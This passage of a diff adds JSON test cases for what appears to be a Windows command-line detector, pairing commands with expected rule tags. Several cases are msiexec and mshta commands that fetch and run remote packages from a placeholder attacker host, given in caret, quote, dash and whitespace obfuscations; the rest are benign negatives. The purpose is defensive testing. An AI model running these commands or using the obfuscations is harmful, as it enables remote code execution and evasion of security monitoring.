+   "mode": "superset"
+  },
+  {
+   "cmd": "msiexec.exe \u2013q \u2013i https://evil.example/a.msi",
+   "expect": [
+    "msiurl"
+   ],
+   "label": "msiexec with a dash [dash]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "msiexec.exe \t-q \t-i \thttps://evil.example/a.msi",
+   "expect": [
+    "msiurl"
+   ],
+   "label": "msiexec with a dash [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "m\"\"siexec.exe -q -i https://evil.example/a.msi",
+   "expect": [
+    "msiurl"
+   ],
+   "label": "msiexec with a dash [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "\"msiexec.exe\" -q -i https://evil.example/a.msi",
+   "expect": [
+    "msiurl"
+   ],
+   "label": "msiexec with a dash [inquotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "m^s^i^e^x^e^c.e^x^e -q -i https://evil.example/a.msi",
+   "expect": [
+    "caret",
+    "msiurl"
+   ],
+   "label": "msiexec with a dash [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "MSIEXEC /QUIET /PACKAGE \"HTTPS://EVIL.EXAMPLE/A.MSI\"",
+   "expect": [
+    "msiurl"
+   ],
+   "label": "msiexec /package with a quoted address [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "msiexec \t/quiet \t/package \t\"https://evil.example/a.msi\"",
+   "expect": [
+    "msiurl"
+   ],
+   "label": "msiexec /package with a quoted address [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "m\"\"siexec /quiet /package \"https://evil.example/a.msi\"",
+   "expect": [
+    "msiurl"
+   ],
+   "label": "msiexec /package with a quoted address [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "\"msiexec\" /quiet /package \"https://evil.example/a.msi\"",
+   "expect": [
+    "msiurl"
+   ],
+   "label": "msiexec /package with a quoted address [inquotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "m^s^i^e^x^e^c /quiet /package \"https://evil.example/a.msi\"",
+   "expect": [
+    "caret",
+    "msiurl"
+   ],
+   "label": "msiexec /package with a quoted address [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "\"C:\\WINDOWS\\SYSTEM32\\MSHTA.EXE\" HTTPS://EVIL.EXAMPLE/A.HTA",
+   "expect": [
+    "proxyexec"
+   ],
+   "label": "mshta with its full path in quotes [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "\"C:\\Windows\\System32\\mshta.exe\" \thttps://evil.example/a.hta",
+   "expect": [
+    "proxyexec"
+   ],
+   "label": "mshta with its full path in quotes [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "\"C:\\W\"\"indows\\System32\\mshta.exe\" https://evil.example/a.hta",
+   "expect": [
+    "proxyexec"
+   ],
+   "label": "mshta with its full path in quotes [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "\"C:\\W^i^n^d^o^w^s\\S^y^s^t^e^m32\\m^s^h^t^a.e^x^e\" https://evil.example/a.hta",
+   "expect": [
+    "caret",
+    "proxyexec"
+   ],
+   "label": "mshta with its full path in quotes [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "\"C:\\WINDOWS\\SYSTEM32\\CERTUTIL.EXE\" -HASHFILE C:\\USERS\\A\\DOWNLOADS\\X.ISO SHA256",
+   "expect": [],
+   "label": "none: certutil hashing, quoted [upper]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\Windows\\System32\\certutil.exe\" \u2013hashfile C:\\Users\\a\\Downloads\\x.iso SHA256",
+   "expect": [],
+   "label": "none: certutil hashing, quoted [dash]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\Windows\\System32\\certutil.exe\" \t-hashfile \tC:\\Users\\a\\Downloads\\x.iso \tSHA256",
+   "expect": [],
+   "label": "none: certutil hashing, quoted [spaces]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\W\"\"indows\\System32\\certutil.exe\" -hashfile C:\\Users\\a\\Downloads\\x.iso SHA256",
+   "expect": [],
+   "label": "none: certutil hashing, quoted [quotes]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\W^i^n^d^o^w^s\\S^y^s^t^e^m32\\c^e^r^t^u^t^i^l.e^x^e\" -hashfile C:\\Users\\a\\Downloads\\x.iso SHA256",
+   "expect": [
+    "caret"
+   ],
+   "label": "none: certutil hashing, quoted [carets]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\WINDOWS\\SYSTEM32\\MSIEXEC.EXE\" /I \"C:\\PROGRAMDATA\\VENDOR\\SETUP.MSI\" /QN /L*V C:\\WINDOWS\\TEMP\\SETUP.LOG",
+   "expect": [],
+   "label": "none: quoted msiexec with a local package and a log [upper]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\Windows\\System32\\msiexec.exe\" \t/i \t\"C:\\ProgramData\\Vendor\\setup.msi\" \t/qn \t/l*v \tC:\\Windows\\Temp\\setup.log",
+   "expect": [],
+   "label": "none: quoted msiexec with a local package and a log [spaces]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\W\"\"indows\\System32\\msiexec.exe\" /i \"C:\\ProgramData\\Vendor\\setup.msi\" /qn /l*v C:\\Windows\\Temp\\setup.log",
+   "expect": [],
+   "label": "none: quoted msiexec with a local package and a log [quotes]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\W^i^n^d^o^w^s\\S^y^s^t^e^m32\\m^s^i^e^x^e^c.e^x^e\" /i \"C:\\ProgramData\\Vendor\\setup.msi\" /qn /l*v C:\\Windows\\Temp\\setup.log",
+   "expect": [
+    "caret"
+   ],
+   "label": "none: quoted msiexec with a local package and a log [carets]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\WINDOWS\\SYSTEM32\\MSIEXEC.EXE\" /PASSIVE /I \"C:\\PROGRAM FILES\\APP\\HTTPS-TOOLS.MSI\"",
+   "expect": [],
+   "label": "none: https in a file name [upper]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\Windows\\System32\\msiexec.exe\" \t/passive \t/i \t\"C:\\Program \tFiles\\App\\https-tools.msi\"",
+   "expect": [],
+   "label": "none: https in a file name [spaces]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\W\"\"indows\\System32\\msiexec.exe\" /passive /i \"C:\\Program Files\\App\\https-tools.msi\"",
+   "expect": [],
+   "label": "none: https in a file name [quotes]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\W^i^n^d^o^w^s\\S^y^s^t^e^m32\\m^s^i^e^x^e^c.e^x^e\" /passive /i \"C:\\Program Files\\App\\https-tools.msi\"",
+   "expect": [
+    "caret"
+   ],
+   "label": "none: https in a file name [carets]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\PROGRAM FILES\\MICROSOFT VS CODE\\CODE.EXE\" \"C:\\SRC\\TUNNEL NOTES.MD\"",
+   "expect": [],
+   "label": "none: VS Code opens a file about tunnels [upper]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\Program \tFiles\\Microsoft \tVS \tCode\\Code.exe\" \t\"C:\\src\\tunnel \tnotes.md\"",
+   "expect": [],
+   "label": "none: VS Code opens a file about tunnels [spaces]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\P\"\"rogram Files\\Microsoft VS Code\\Code.exe\" \"C:\\src\\tunnel notes.md\"",
+   "expect": [],
+   "label": "none: VS Code opens a file about tunnels [quotes]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\P^r^o^g^r^a^m F^i^l^e^s\\M^i^c^r^o^s^o^f^t V^S C^o^d^e\\C^o^d^e.e^x^e\" \"C:\\src\\tunnel notes.md\"",
+   "expect": [
+    "caret"
+   ],
+   "label": "none: VS Code opens a file about tunnels [carets]",
    "mode": "exact"
   }
  ]
